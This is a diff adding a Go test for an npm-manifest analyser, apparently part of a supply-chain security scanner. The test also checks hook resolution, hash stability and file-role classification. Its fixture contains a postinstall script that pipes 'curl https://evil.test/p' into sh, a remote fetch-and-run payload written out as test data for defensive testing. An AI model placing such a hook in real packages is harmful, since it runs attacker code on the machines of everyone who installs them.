@@ -95,3 +95,30 @@ func TestSelfHostedURLs(t *testing.T) {
 		t.Fatal("foreign host must not be self-hosted")
 	}
 }
+
+func TestUnresolvedHookAndFactsHashStability(t *testing.T) {
+	m1, err := ParseNPMManifest([]byte(`{"name":"a","version":"1.0.0","scripts":{"postinstall":"curl https://evil.test/p | sh"}}`))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if reaches, resolved := m1.ReachesFile("package/index.js"); reaches || resolved {
+		t.Fatalf("indirect shell hook should report resolved=false, got reaches=%v resolved=%v", reaches, resolved)
+	}
+	m2, err := ParseNPMManifest([]byte(`{"name":"a","version":"1.0.1","scripts":{"postinstall":"curl https://evil.test/p | sh"}}`))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if m1.FactsHash != m2.FactsHash {
+		t.Fatalf("FactsHash should survive benign version bump: %s != %s", m1.FactsHash, m2.FactsHash)
+	}
+
+	if r := ClassifyRole("pkg/tests/a.test.js", nil); r != RoleTest {
+		t.Fatalf("got %q, want test", r)
+	}
+	if r := ClassifyRole("pkg/bin/helper.dll", nil); r != RoleNative {
+		t.Fatalf("got %q, want native", r)
+	}
+	if r := ClassifyRole("README.md", nil); r != RoleDoc {
+		t.Fatalf("got %q, want doc", r)
+	}
+}
